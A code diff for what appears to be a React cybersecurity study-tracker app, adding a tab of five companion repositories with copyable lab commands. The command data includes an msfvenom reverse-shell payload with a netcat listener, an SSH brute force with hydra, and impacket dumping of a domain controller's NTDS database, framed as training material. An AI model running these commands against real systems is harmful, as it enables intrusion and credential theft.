@@ -14,7 +14,15 @@ import {
   Copy,
   ChevronDown,
   ChevronUp,
-  FileSpreadsheet
+  FileSpreadsheet,
+  Github,
+  Star,
+  Bookmark,
+  Sparkles,
+  Layers,
+  Heart,
+  Cpu,
+  Check
 } from 'lucide-react';
 import ExcelJS from 'exceljs';
 
@@ -32,6 +40,191 @@ interface DayData {
   difficulty: "Beginner" | "Intermediate" | "Advanced";
   outcome: string;
 }
+
+interface RepoData {
+  id: string;
+  name: string;
+  repoPath: string;
+  url: string;
+  focus: string;
+  description: string;
+  alignment: string;
+  linkedPhases: string[];
+  keyTopics: string[];
+  commands: { cmd: string; desc: string }[];
+  resources: { name: string; url: string; badge: string }[];
+}
+
+const masteryRepos: RepoData[] = [
+  {
+    id: "hacker-roadmap",
+    name: "Hacker Roadmap",
+    repoPath: "vesperanocturne/hacker-roadmap",
+    url: "https://github.com/vesperanocturne/hacker-roadmap",
+    focus: "Hands-on Offensive Pentester Methodology",
+    description: "The premier handbook for practical penetration testing. This roadmap walks through active reconnaissance, scanning tactics, automated sweeps, vulnerability vetting, exploitation rules, and system penetration.",
+    alignment: "Perfect for Phase 4 (Ethical Hacking & Penetration Testing, Days 121–210)",
+    linkedPhases: ["Phase 4"],
+    keyTopics: [
+      "Active Red-Teaming Methodologies & Rules of Engagement",
+      "Comprehensive Host Scanning Frameworks (Nmap parameters, Port sweeps)",
+      "Automated directory spidering & hidden directory enumeration",
+      "Credentials brute-forcing & multi-threaded target cracking"
+    ],
+    commands: [
+      {
+        cmd: "nmap -sC -sV -A -oN target_scan.txt 10.10.10.10",
+        desc: "Scan target IP for all active services, running service versions, and standard safe script audits."
+      },
+      {
+        cmd: "gobuster dir -u http://10.10.10.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html",
+        desc: "Automated active directory discovery searching for hidden paths, web scripts, and directories."
+      },
+      {
+        cmd: "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.10 -t 4",
+        desc: "Execute a multi-threaded parallel brute force attempt targeting SSH services using a wordlist."
+      }
+    ],
+    resources: [
+      { name: "Official Repository", url: "https://github.com/vesperanocturne/hacker-roadmap", badge: "GitHub" },
+      { name: "TryHackMe Pentest Track", url: "https://tryhackme.com/path/outline/pentesting", badge: "Lab Practice" },
+      { name: "Kali Security Kit Documentation", url: "https://www.kali.org/tools/", badge: "Tool Docs" }
+    ]
+  },
+  {
+    id: "Ultimate-Hacker-Roadmap",
+    name: "Ultimate Hacker Roadmap",
+    repoPath: "vesperanocturne/Ultimate-Hacker-Roadmap",
+    url: "https://github.com/vesperanocturne/Ultimate-Hacker-Roadmap",
+    focus: "Low-level Systems Programming & Advanced Domain Explodes",
+    description: "An academic-level deep dive into lower-level operating system internals, assembly logic, advanced Active Directory post-exploitation scenarios, LSASS memory dumping, and ticket-forgery mechanics.",
+    alignment: "Perfect for Phase 3 & 4 (System Security + Exploit Delivery, Days 76–210)",
+    linkedPhases: ["Phase 3", "Phase 4"],
+    keyTopics: [
+      "Low-level System architecture, memory registers & assembly fundamentals",
+      "Active Directory Domain infrastructure (Kerberoasting, AS-REP roasting)",
+      "Mimikatz password/credentials harvesting & LSA credential caching checks",
+      "PowerShell post-exploitation framework automation & lateral movement"
+    ],
+    commands: [
+      {
+        cmd: "python3 GetNPUsers.py active.directory/ -no-pass -usersfile users.txt",
+        desc: "Extract Kerberos pre-authentication hashes for users mapped to AS-REP Roasting checks."
+      },
+      {
+        cmd: "impacket-secretsdump active.directory/administrator:password@10.10.10.10 -just-dc-ntds",
+        desc: "Remotely communicate with active directory domain controllers to dump the entire NTDS active directory database."
+      },
+      {
+        cmd: "bloodhound-python -u 'user' -p 'pass' -d active.directory -dc dc01.active.directory -c All",
+        desc: "Gather extensive Active Directory forest topology details to ingest paths in BloodHound UI."
+      }
+    ],
+    resources: [
+      { name: "Official Repository", url: "https://github.com/vesperanocturne/Ultimate-Hacker-Roadmap", badge: "GitHub" },
+      { name: "Impacket Software Toolset", url: "https://github.com/fortra/impacket", badge: "Exploit Toolkit" },
+      { name: "AD Hacking Field Manual", url: "https://wadcoms.github.io/", badge: "Cheat Sheet" }
+    ]
+  },
+  {
+    id: "Ethical-Hacking-Roadmap",
+    name: "Ethical Hacking Roadmap",
+    repoPath: "vesperanocturne/Ethical-Hacking-Roadmap",
+    url: "https://github.com/vesperanocturne/Ethical-Hacking-Roadmap",
+    focus: "Certified Offensive Security Path & Exam Blueprints",
+    description: "A highly-structured pathway tailored specifically for certified offensive-security tracks (CSCP, eJPT, eWPT, and OSCP targets). Covers hand-assembled payloads, memory buffer overflows, and reporting frameworks.",
+    alignment: "Perfect for Phase 4: Ethical Hacking & Phase 7: Career Launch (Days 121–210 & 301–360)",
+    linkedPhases: ["Phase 4", "Phase 7"],
+    keyTopics: [
+      "Offensive certification syllabus path maps (eJPT, OSCP, PNPT)",
+      "Targeted memory buffer overflows: EIP manipulation and bad-char isolation",
+      "Handwritten payload shellcodes & evasive payload deliveries",
+      "Professional OSCP-grade compromise reports & technical remediation briefs"
+    ],
+    commands: [
+      {
+        cmd: "msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f exe -o payload_backup.exe",
+        desc: "Compile custom standalone windows reverse executable payload targeting listener host IP."
+      },
+      {
+        cmd: "nc -lvnp 4444",
+        desc: "Launch generic recursive multi-platform incoming TCP raw listener terminal."
+      },
+      {
+        cmd: "pattern_create.rb -l 5000",
+        desc: "Create uniquely repeating cyclic text strings to help identify direct offset parameters in buffer crashes."
+      }
+    ],
+    resources: [
+      { name: "Official Repository", url: "https://github.com/vesperanocturne/Ethical-Hacking-Roadmap", badge: "GitHub" },
+      { name: "OffSec OSCP Cert Plan", url: "https://www.offsec.com/courses/pen-200/", badge: "Syllabus Guide" },
+      { name: "PortSwigger Web Academy", url: "https://portswigger.net/web-security", badge: "Active Training" }
+    ]
+  },
+  {
+    id: "awesome-ethical-hacking-resources",
+    name: "Awesome Ethical Hacking Resources",
+    repoPath: "vesperanocturne/awesome-ethical-hacking-resources",
+    url: "https://github.com/vesperanocturne/awesome-ethical-hacking-resources",
+    focus: "The Ultimate Cybersecurity Content Repository Vault",
+    description: "The complete, curated companion vault covering cybersecurity learning databases. Hundreds of book titles, free courses, cheat sheets, wargame platforms, capture-the-flag contests, and active blogs.",
+    alignment: "Universal study companion mapping across all 360 Days",
+    linkedPhases: ["Phase 1", "Phase 2", "Phase 3", "Phase 4", "Phase 5", "Phase 6", "Phase 7"],
+    keyTopics: [
+      "Extensive index of active training platforms (OverTheWire, VulnHub, CyberSec Labs)",
+      "Curated technical reading materials (Pentesting, Reverse Engineering, Threat Intel)",
+      "UNIX privilege escalation SUID GTFOBins & Windows LOLBAS templates",
+      "Reverse Engineering, cryptography, radio-frequencies, and hardware safety"
+    ],
+    commands: [
+      {
+        cmd: "curl -s https://gtfobins.github.io/ | grep -i 'suid'",
+        desc: "Inspect active Unix local privilege escalation helpers using overprivileged GTFOBins mappings."
+      }
+    ],
+    resources: [
+      { name: "Official Repository", url: "https://github.com/vesperanocturne/awesome-ethical-hacking-resources", badge: "GitHub" },
+      { name: "OverTheWire Bandit Labs", url: "https://overthewire.org/wargames/bandit/", badge: "CLI Training" },
+      { name: "Hack The Box Academy", url: "https://academy.hackthebox.com/", badge: "Complex Labs" },
+      { name: "GTFOBins Linux Exploit Index", url: "https://gtfobins.github.io/", badge: "Bypass Vectors" }
+    ]
+  },
+  {
+    id: "Cybersecurity-Mastery-Roadmap",
+    name: "Cybersecurity Mastery Roadmap",
+    repoPath: "vesperanocturne/Cybersecurity-Mastery-Roadmap",
+    url: "https://github.com/vesperanocturne/Cybersecurity-Mastery-Roadmap",
+    focus: "Dual-Sided Defensive Security & Cloud Incident Response",
+    description: "Balancing red-team offenses with highly detailed blue-team cyber defenses. Features memory forensics (Volatility), SIEM analysis (Splunk query syntax), firewall designs, and cloud infrastructure compliance guidelines.",
+    alignment: "Perfect for Phase 2, 5 & 6 (Fundamentals + Threat Hunting + DevSecOps, Days 31–75 & 211–300)",
+    linkedPhases: ["Phase 2", "Phase 5", "Phase 6"],
+    keyTopics: [
+      "Incident Response & Digital Forensics (Volatility RAM analysis, activity pipelines)",
+      "SIEM Event log aggregation & query logic (Splunk Search Processing Language)",
+      "Docker/Kubernetes orchestration container scans & Cloud IAM security policies",
+      "Network intrusion detection systems (Snort architectures, pfSense configurations)"
+    ],
+    commands: [
+      {
+        cmd: "volatility -f win_mem_image.raw --profile=Win10x64_17134 pstree",
+        desc: "Perform RAM image evaluations, plotting the active running application hierarchy trees."
+      },
+      {
+        cmd: "yara -r -w malware_detect_rules.yar /target/host/directory/",
+        desc: "Initiate multi-threaded file sweeps using custom compiled YARA pattern-match signature files."
+      },
+      {
+        cmd: "index=security EventCode=4624 | stats count by user, src_ip | sort - count",
+        desc: "Analyze SIEM events to aggregate successful system authentications, highlighting suspicious IP sources."
+      }
+    ],
+    resources: [
+      { name: "Official Repository", url: "https://github.com/vesperanocturne/Cybersecurity-Mastery-Roadmap", badge: "GitHub" },
+      { name: "Volatility Core Toolkit", url: "https://github.com/volatilityfoundation/volatility", badge: "Forensics Engine" },
+      { name: "Sigma Unified Rules Index", url: "https://github.com/SigmaHQ/sigma", badge: "Threat Hunting" }
+    ]
+  }
+];
 
 // Compact, highly optimized dynamic generator for the 360-day curriculum
 const generate360Days = (): DayData[] => {
@@ -573,6 +766,21 @@ export default function App() {
   const [searchTerm, setSearchTerm] = useState<string>("");
   const [selectedDay, setSelectedDay] = useState<DayData | null>(null);
   
+  // Tab routing: curriculum vs github-vault
+  const [activeTab, setActiveTab] = useState<"curriculum" | "github-vault">("curriculum");
+  const [selectedRepoId, setSelectedRepoId] = useState<string>("hacker-roadmap");
+  const [copiedText, setCopiedText] = useState<string | null>(null);
+
+  // Local storage tracker for companion repositories status
+  const [repoStates, setRepoStates] = useState<Record<string, "In Progress" | "Completed" | "Starred" | "">>(() => {
+    try {
+      const saved = localStorage.getItem("cyber_roadmap_repos");
+      return saved ? JSON.parse(saved) : {};
+    } catch {
+      return {};
+    }
+  });
+
   // Local storage trackers for progress persistences
   const [completedDays, setCompletedDays] = useState<Record<number, "✅" | "⏳" | "">>(() => {
     try {
@@ -599,6 +807,24 @@ export default function App() {
   useEffect(() => {
     localStorage.setItem("cyber_roadmap_notes", JSON.stringify(notes));
   }, [notes]);
+
+  useEffect(() => {
+    localStorage.setItem("cyber_roadmap_repos", JSON.stringify(repoStates));
+  }, [repoStates]);
+
+  const toggleRepoStatus = (repoId: string, status: "In Progress" | "Completed" | "Starred" | "") => {
+    setRepoStates(prev => {
+      const current = prev[repoId] || "";
+      const next = current === status ? "" : status;
+      return { ...prev, [repoId]: next };
+    });
+  };
+
+  const handleCopyCommand = (cmd: string, id: string) => {
+    navigator.clipboard.writeText(cmd);
+    setCopiedText(id);
+    setTimeout(() => setCopiedText(null), 2000);
+  };
 
   const toggleStatus = (dayNum: number) => {
     setCompletedDays(prev => {
@@ -891,111 +1117,348 @@ export default function App() {
           </div>
         </section>
 
-        {/* Phase Layout Tabs selectors */}
-        <section className="bg-white rounded-xl shadow-sm border border-slate-200 overflow-hidden mb-8">
-          <div className="border-b border-slate-200 bg-slate-50 p-4">
-            <h2 className="text-base font-bold tracking-tight text-slate-900 flex items-center gap-2">
-              <BookOpen className="w-5 h-5 text-slate-500" />
-              CYBERSECURTY CORE CURRICULUM TIMELINE
-            </h2>
-          </div>
-          <div className="flex flex-wrap border-b border-slate-100 bg-white">
-            {uniquePhases.map(p => (
-              <button
-                key={p.id}
-                onClick={() => setSelectedPhase(p.id)}
-                className={`flex-1 min-w-[200px] text-center px-4 py-3 text-xs md:text-sm font-semibold border-b-2 hover:bg-slate-50 cursor-pointer transition ${
-                  selectedPhase === p.id 
-                    ? "border-blue-600 text-blue-600 bg-blue-50/20" 
-                    : "border-transparent text-slate-600 hover:text-slate-900"
-                }`}
-              >
-                {p.name}
-              </button>
-            ))}
-          </div>
+        {/* Toggle Hub Selection View */}
+        <div className="flex justify-center gap-4 mb-8 bg-slate-900/5 p-1.5 rounded-2xl max-w-md mx-auto border border-slate-200">
+          <button 
+            id="view-curriculum-tab"
+            onClick={() => setActiveTab("curriculum")}
+            className={`flex-1 py-3 px-4 rounded-xl font-bold text-sm tracking-tight transition flex items-center justify-center gap-2 cursor-pointer ${
+              activeTab === "curriculum"
+                ? "bg-slate-900 text-white shadow-md"
+                : "text-slate-600 hover:text-slate-900"
+            }`}
+          >
+            <BookOpen className="w-4 h-4" />
+            360-Day Curriculum
+          </button>
+          <button 
+            id="view-github-suite-tab"
+            onClick={() => setActiveTab("github-vault")}
+            className={`flex-1 py-3 px-4 rounded-xl font-bold text-sm tracking-tight transition flex items-center justify-center gap-2 cursor-pointer ${
+              activeTab === "github-vault"
+                ? "bg-slate-900 text-white shadow-md"
+                : "text-slate-600 hover:text-slate-900"
+            }`}
+          >
+            <Github className="w-4 h-4" />
+            Mastery GitHub Repos
+          </button>
+        </div>
 
-          {/* Filtering Search row */}
-          <div className="p-4 border-b border-slate-100 bg-white flex flex-col md:flex-row gap-4 justify-between items-center">
-            <div className="relative w-full md:max-w-md">
-              <div className="absolute inset-y-0 left-0 pl-3 flex items-center pointer-events-none">
-                <Search className="h-4 w-4 text-slate-400" />
-              </div>
-              <input
-                type="text"
-                placeholder="Search daily topics, domains, or study key terms..."
-                value={searchTerm}
-                onChange={e => setSearchTerm(e.target.value)}
-                className="block w-full pl-10 pr-3 py-2 border border-slate-200 rounded-lg text-sm bg-slate-50 placeholder-slate-400 focus:outline-none focus:ring-1 focus:ring-blue-500 focus:border-blue-500"
-              />
+        {activeTab === "curriculum" ? (
+          /* Phase Layout Tabs selectors */
+          <section className="bg-white rounded-xl shadow-sm border border-slate-200 overflow-hidden mb-8">
+            <div className="border-b border-slate-200 bg-slate-50 p-4">
+              <h2 className="text-base font-bold tracking-tight text-slate-900 flex items-center gap-2">
+                <BookOpen className="w-5 h-5 text-slate-500" />
+                CYBERSECURTY CORE CURRICULUM TIMELINE
+              </h2>
             </div>
-            
-            <div className="text-xs text-slate-400 font-medium">
-              Showing {filteredDays.length} of {roadmap.filter(d => d.phaseId === selectedPhase).length} Days in Current Phase
-            </div>
-          </div>
-
-          {/* Days Grid Scroll view */}
-          <div id="calendar-days-grid" className="p-6 bg-slate-50/50 grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
-            {filteredDays.map(item => {
-              const status = completedDays[item.day] || "";
-              return (
-                <div 
-                  key={item.day}
-                  className={`bg-white rounded-xl border p-5 shadow-sm transition hover:shadow-md cursor-pointer flex flex-col justify-between ${
-                    status === "✅" ? "border-emerald-200 bg-emerald-50/5" : (status === "⏳" ? "border-amber-200 bg-amber-50/5" : "border-slate-200")
+            <div className="flex flex-wrap border-b border-slate-100 bg-white">
+              {uniquePhases.map(p => (
+                <button
+                  key={p.id}
+                  onClick={() => setSelectedPhase(p.id)}
+                  className={`flex-1 min-w-[200px] text-center px-4 py-3 text-xs md:text-sm font-semibold border-b-2 hover:bg-slate-50 cursor-pointer transition ${
+                    selectedPhase === p.id 
+                      ? "border-blue-600 text-blue-600 bg-blue-50/20" 
+                      : "border-transparent text-slate-600 hover:text-slate-900"
                   }`}
-                  onClick={() => setSelectedDay(item)}
                 >
-                  <div>
-                    <div className="flex items-center justify-between mb-3.5">
-                      <div className="flex items-center gap-2">
-                        <span className="font-bold text-slate-900 bg-slate-100 px-2.5 py-0.5 rounded text-xs">
-                          Day {item.day}
-                        </span>
-                        <span className="text-xs text-slate-400">
-                          Week {item.week}
-                        </span>
+                  {p.name}
+                </button>
+              ))}
+            </div>
+
+            {/* Filtering Search row */}
+            <div className="p-4 border-b border-slate-100 bg-white flex flex-col md:flex-row gap-4 justify-between items-center">
+              <div className="relative w-full md:max-w-md">
+                <div className="absolute inset-y-0 left-0 pl-3 flex items-center pointer-events-none">
+                  <Search className="h-4 w-4 text-slate-400" />
+                </div>
+                <input
+                  type="text"
+                  placeholder="Search daily topics, domains, or study key terms..."
+                  value={searchTerm}
+                  onChange={e => setSearchTerm(e.target.value)}
+                  className="block w-full pl-10 pr-3 py-2 border border-slate-200 rounded-lg text-sm bg-slate-50 placeholder-slate-400 focus:outline-none focus:ring-1 focus:ring-blue-500 focus:border-blue-500"
+                />
+              </div>
+              
+              <div className="text-xs text-slate-400 font-medium">
+                Showing {filteredDays.length} of {roadmap.filter(d => d.phaseId === selectedPhase).length} Days in Current Phase
+              </div>
+            </div>
+
+            {/* Days Grid Scroll view */}
+            <div id="calendar-days-grid" className="p-6 bg-slate-50/50 grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
+              {filteredDays.map(item => {
+                const status = completedDays[item.day] || "";
+                return (
+                  <div 
+                    key={item.day}
+                    className={`bg-white rounded-xl border p-5 shadow-sm transition hover:shadow-md cursor-pointer flex flex-col justify-between ${
+                      status === "✅" ? "border-emerald-200 bg-emerald-50/5" : (status === "⏳" ? "border-amber-200 bg-amber-50/5" : "border-slate-200")
+                    }`}
+                    onClick={() => setSelectedDay(item)}
+                  >
+                    <div>
+                      <div className="flex items-center justify-between mb-3.5">
+                        <div className="flex items-center gap-2">
+                          <span className="font-bold text-slate-900 bg-slate-100 px-2.5 py-0.5 rounded text-xs">
+                            Day {item.day}
+                          </span>
+                          <span className="text-xs text-slate-400">
+                            Week {item.week}
+                          </span>
+                        </div>
+                        
+                        {/* Active click status indicators */}
+                        <button 
+                          onClick={(e) => {
+                            e.stopPropagation();
+                            toggleStatus(item.day);
+                          }}
+                          className={`w-8 h-8 rounded-full border flex items-center justify-center transition hover:scale-105 cursor-pointer ${
+                            status === "✅" 
+                              ? "bg-emerald-100 border-emerald-300 text-emerald-700" 
+                              : (status === "⏳" 
+                                ? "bg-amber-100 border-amber-300 text-amber-700" 
+                                : "bg-slate-50 hover:bg-slate-100 border-slate-200 text-slate-400")
+                          }`}
+                          title="Toggle: Not Started -> In Progress -> Completed"
+                        >
+                          {status === "✅" ? "✓" : (status === "⏳" ? "⏳" : "+")}
+                        </button>
                       </div>
-                      
-                      {/* Active click status indicators */}
-                      <button 
-                        onClick={(e) => {
-                          e.stopPropagation();
-                          toggleStatus(item.day);
-                        }}
-                        className={`w-8 h-8 rounded-full border flex items-center justify-center transition hover:scale-105 cursor-pointer ${
-                          status === "✅" 
-                            ? "bg-emerald-100 border-emerald-300 text-emerald-700" 
-                            : (status === "⏳" 
-                              ? "bg-amber-100 border-amber-300 text-amber-700" 
-                              : "bg-slate-50 hover:bg-slate-100 border-slate-200 text-slate-400")
-                        }`}
-                        title="Toggle: Not Started -> In Progress -> Completed"
-                      >
-                        {status === "✅" ? "✓" : (status === "⏳" ? "⏳" : "+")}
-                      </button>
+
+                      <div className="text-xs font-bold text-blue-600 uppercase tracking-wider mb-1">{item.domain}</div>
+                      <h3 className="text-base font-bold text-slate-900 leading-snug line-clamp-2">{item.topic}</h3>
+                      <p className="text-xs text-slate-500 mt-2 line-clamp-2">{item.outcome}</p>
                     </div>
 
-                    <div className="text-xs font-bold text-blue-600 uppercase tracking-wider mb-1">{item.domain}</div>
-                    <h3 className="text-base font-bold text-slate-900 leading-snug line-clamp-2">{item.topic}</h3>
-                    <p className="text-xs text-slate-500 mt-2 line-clamp-2">{item.outcome}</p>
+                    <div className="mt-5 pt-3.5 border-t border-slate-100 flex items-center justify-between text-xs text-slate-400 font-medium">
+                      <span className="flex items-center gap-1">
+                        Difficulty: 
+                        <strong className={`font-semibold ${
+                          item.difficulty === "Advanced" ? "text-rose-500" : (item.difficulty === "Intermediate" ? "text-amber-500" : "text-emerald-500")
+                        }`}>{item.difficulty}</strong>
+                      </span>
+                      <span>Est Time: {item.hours} hrs</span>
+                    </div>
+                  </div>
+                );
+              })}
+            </div>
+          </section>
+        ) : (
+          /* REPOSITORY VAULT VIEW */
+          <div id="github-mastery-vault" className="space-y-8 animate-fade-in mb-10">
+            {/* Header / Intro section */}
+            <div className="bg-slate-900 text-white p-6 md:p-8 rounded-2xl shadow-md border border-slate-800 flex flex-col md:flex-row justify-between items-center gap-6">
+              <div className="space-y-2">
+                <div className="inline-flex items-center gap-2 bg-blue-500/20 text-blue-400 px-3 py-1 rounded-full text-xs font-bold font-mono">
+                  <Sparkles className="w-3.5 h-3.5" />
+                  AUTHORED BY @VESPERANOCTURNE
+                </div>
+                <h2 className="text-xl md:text-3xl font-extrabold tracking-tight">Cybersecurity Mastery Suite</h2>
+                <p className="text-slate-300 text-xs md:text-sm max-w-2xl leading-relaxed">
+                  These 5 popular open-source repositories provide academic-grade command matrices, curriculum paths, and reference guides that sync directly alongside your 360-day study tracker. Check off repositories to bookmark progress.
+                </p>
+              </div>
+              <div className="bg-white/5 backdrop-blur-sm p-4 rounded-xl border border-white/10 text-center w-full md:w-auto shrink-0 min-w-[150px]">
+                <div className="text-2xl font-black text-amber-400 font-mono">5 / 5</div>
+                <div className="text-[10px] text-slate-400 uppercase tracking-wider font-semibold mt-0.5">Master Repos</div>
+              </div>
+            </div>
+
+            {/* Repos Cards Matrix */}
+            <div className="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-5 gap-4">
+              {masteryRepos.map(repo => {
+                const state = repoStates[repo.id] || "";
+                const isSelected = selectedRepoId === repo.id;
+                
+                // Get appropriate descriptive icon
+                let IconComponent = Terminal;
+                if (repo.id === "Ultimate-Hacker-Roadmap") IconComponent = Cpu;
+                if (repo.id === "Ethical-Hacking-Roadmap") IconComponent = Shield;
+                if (repo.id === "awesome-ethical-hacking-resources") IconComponent = Bookmark;
+                if (repo.id === "Cybersecurity-Mastery-Roadmap") IconComponent = Layers;
+
+                return (
+                  <div 
+                    key={repo.id}
+                    onClick={() => setSelectedRepoId(repo.id)}
+                    className={`bg-white rounded-xl border p-5 shadow-sm transition hover:shadow-md cursor-pointer flex flex-col justify-between select-none ${
+                      isSelected 
+                        ? "border-blue-600 ring-2 ring-blue-600/15 bg-blue-50/5" 
+                        : "border-slate-200"
+                    }`}
+                  >
+                    <div>
+                      <div className="flex items-center justify-between mb-4">
+                        <div className={`p-2 rounded-lg ${isSelected ? "bg-blue-600 text-white" : "bg-slate-100 text-slate-600"}`}>
+                          <IconComponent className="w-5 h-5" />
+                        </div>
+                        {/* Interactive local status buttons on card directly */}
+                        <div className="flex items-center gap-1.5" onClick={e => e.stopPropagation()}>
+                          <button
+                            onClick={() => toggleRepoStatus(repo.id, "Starred")}
+                            className={`p-1 rounded hover:bg-slate-100 transition truncate text-xs ${state === "Starred" ? "text-amber-500 scale-110" : "text-slate-300 hover:text-slate-500"}`}
+                            title="Star Repository"
+                          >
+                            ★
+                          </button>
+                          <button
+                            onClick={() => toggleRepoStatus(repo.id, "In Progress")}
+                            className={`p-1 rounded hover:bg-slate-100 transition truncate text-xs ${state === "In Progress" ? "text-blue-500 scale-110 font-bold" : "text-slate-300 hover:text-slate-500"}`}
+                            title="Mark Active Study"
+                          >
+                            ⏳
+                          </button>
+                          <button
+                            onClick={() => toggleRepoStatus(repo.id, "Completed")}
+                            className={`p-1 rounded hover:bg-slate-100 transition truncate text-xs ${state === "Completed" ? "text-emerald-500 scale-110 font-bold" : "text-slate-300 hover:text-slate-500"}`}
+                            title="Mark Fully Read"
+                          >
+                            ✓
+                          </button>
+                        </div>
+                      </div>
+
+                      <h3 className="font-extrabold text-slate-900 leading-tight text-sm tracking-tight">{repo.name}</h3>
+                      <p className="text-[10px] text-slate-400 font-mono mt-0.5">@{repo.repoPath}</p>
+                      <p className="text-xs text-slate-500 mt-2.5 line-clamp-3 leading-normal">{repo.focus}</p>
+                    </div>
+
+                    <div className="mt-4 pt-3.5 border-t border-slate-100 flex items-center justify-between">
+                      <span className="text-[10px] font-bold uppercase tracking-wide text-blue-600">
+                        {repo.linkedPhases.length === 7 ? "All Phases" : repo.linkedPhases.join(" & ")}
+                      </span>
+                      {state && (
+                        <span className={`text-[9px] font-bold px-1.5 py-0.5 rounded ${
+                          state === "Completed" ? "bg-emerald-100 text-emerald-800" : (state === "In Progress" ? "bg-blue-100 text-blue-800" : "bg-amber-100 text-amber-800")
+                        }`}>
+                          {state}
+                        </span>
+                      )}
+                    </div>
+                  </div>
+                );
+              })}
+            </div>
+
+            {/* Selected Work Bench Container */}
+            {(() => {
+              const activeRepo = masteryRepos.find(r => r.id === selectedRepoId) || masteryRepos[0];
+              return (
+                <div className="grid grid-cols-1 lg:grid-cols-3 gap-8 bg-white border border-slate-200 rounded-2xl p-6 md:p-8 shadow-sm">
+                  {/* Repo summary & checklists column */}
+                  <div className="lg:col-span-1 space-y-6">
+                    <div>
+                      <div className="flex items-center gap-2 mb-2 text-slate-400">
+                        <Github className="w-5 h-5" />
+                        <span className="text-xs font-mono font-bold">GITHUB REPO PROFILE</span>
+                      </div>
+                      <h3 className="text-2xl font-extrabold text-slate-900 tracking-tight leading-tight">{activeRepo.name}</h3>
+                      <a 
+                        href={activeRepo.url}
+                        target="_blank"
+                        rel="noopener noreferrer"
+                        className="inline-flex items-center gap-1.5 text-xs text-blue-600 hover:text-blue-800 hover:underline font-semibold mt-1"
+                      >
+                        @{activeRepo.repoPath}
+                        <ExternalLink className="w-3.5 h-3.5" />
+                      </a>
+                      <p className="text-sm text-slate-600 mt-4 leading-relaxed">{activeRepo.description}</p>
+                    </div>
+
+                    <div className="p-4 bg-blue-50/50 rounded-xl border border-blue-100/50">
+                      <h4 className="text-xs font-bold text-blue-700 uppercase tracking-wider mb-1 flex items-center gap-1.5">
+                        <Shield className="w-3.5 h-3.5" />
+                        360-DAY STUDY FOCUS
+                      </h4>
+                      <p className="text-xs text-slate-700 leading-normal font-medium">{activeRepo.alignment}</p>
+                    </div>
+
+                    {/* Resources */}
+                    <div>
+                      <h4 className="text-xs font-bold text-slate-400 uppercase tracking-wider mb-3">RECOMMENDED SITES & TOOLS</h4>
+                      <div className="space-y-2">
+                        {activeRepo.resources.map((res, i) => (
+                          <a
+                            key={i}
+                            href={res.url}
+                            target="_blank"
+                            rel="noopener noreferrer"
+                            className="flex items-center justify-between p-3 rounded-lg border border-slate-200 bg-slate-50 hover:bg-slate-100 transition select-none"
+                          >
+                            <span className="text-xs font-semibold text-slate-700">{res.name}</span>
+                            <span className="text-[10px] bg-slate-200 text-slate-600 font-bold px-2 py-0.5 rounded">
+                              {res.badge}
+                            </span>
+                          </a>
+                        ))}
+                      </div>
+                    </div>
                   </div>
 
-                  <div className="mt-5 pt-3.5 border-t border-slate-100 flex items-center justify-between text-xs text-slate-400 font-medium">
-                    <span className="flex items-center gap-1">
-                      Difficulty: 
-                      <strong className={`font-semibold ${
-                        item.difficulty === "Advanced" ? "text-rose-500" : (item.difficulty === "Intermediate" ? "text-amber-500" : "text-emerald-500")
-                      }`}>{item.difficulty}</strong>
-                    </span>
-                    <span>Est Time: {item.hours} hrs</span>
+                  {/* Syllabus Outline & Command Reference column */}
+                  <div className="lg:col-span-2 space-y-6 lg:border-l lg:border-slate-100 lg:pl-8">
+                    <div>
+                      <h4 className="text-xs font-bold text-slate-400 uppercase tracking-wider mb-3">Key Syllabus & Core Concepts Checklist</h4>
+                      <div className="grid grid-cols-1 md:grid-cols-2 gap-3">
+                        {activeRepo.keyTopics.map((topic, index) => (
+                          <div key={index} className="flex gap-2.5 items-start p-3 bg-slate-50 border border-slate-100 rounded-lg">
+                            <span className="text-blue-600 font-black text-xs mt-0.5">✓</span>
+                            <span className="text-xs text-slate-600 font-medium leading-normal">{topic}</span>
+                          </div>
+                        ))}
+                      </div>
+                    </div>
+
+                    {/* Commands section list (If applicable) */}
+                    <div>
+                      <h4 className="text-xs font-bold text-slate-400 uppercase tracking-wider mb-3">Practical Hacker Command Manual</h4>
+                      <p className="text-xs text-slate-500 mb-3 leading-relaxed">
+                        Learn, analyze, and test these fundamental shell configurations in your lab environments. Click copy to copy directly to your workbench clipboard.
+                      </p>
+                      
+                      <div className="space-y-4">
+                        {activeRepo.commands.map((c, idx) => {
+                          const isCopied = copiedText === `${activeRepo.id}-${idx}`;
+                          return (
+                            <div key={idx} className="space-y-1.5">
+                              <span className="block text-[10px] text-slate-400 uppercase tracking-wider font-bold">
+                                {idx + 1}. {c.desc}
+                              </span>
+                              <div className="bg-slate-900 rounded-lg p-3 flex justify-between items-center gap-3 border border-slate-800">
+                                <code className="text-xs text-emerald-400 font-mono select-all overflow-x-auto whitespace-nowrap block w-full pr-4 py-0.5 scrollbar-thin">
+                                  {c.cmd}
+                                </code>
+                                <button
+                                  onClick={() => handleCopyCommand(c.cmd, `${activeRepo.id}-${idx}`)}
+                                  className={`text-[10px] font-bold px-2 py-1 rounded cursor-pointer transition shrink-0 uppercase tracking-wider flex items-center gap-1 ${
+                                    isCopied 
+                                      ? "bg-emerald-500/20 text-emerald-400" 
+                                      : "bg-white/10 hover:bg-white/20 text-slate-300"
+                                  }`}
+                                >
+                                  <Copy className="w-3 h-3" />
+                                  {isCopied ? "Copied!" : "Copy"}
+                                </button>
+                              </div>
+                            </div>
+                          );
+                        })}
+                      </div>
+                    </div>
                   </div>
                 </div>
               );
-            })}
+            })()}
           </div>
-        </section>
+        )}
 
         {/* Detailed Day Modal Drawer Overlay */}
         {selectedDay && (
@@ -1067,6 +1530,53 @@ export default function App() {
                     <p className="text-slate-700 leading-normal">{selectedDay.outcome}</p>
                   </div>
                 </div>
+
+                {/* Vespera Nocturne Companion Reference Check */}
+                {(() => {
+                  const matchingRepos = masteryRepos.filter(repo => repo.linkedPhases.includes(selectedDay.phaseId));
+                  if (matchingRepos.length === 0) return null;
+                  return (
+                    <div className="p-4 bg-slate-900/5 rounded-xl border border-slate-200 space-y-2.5">
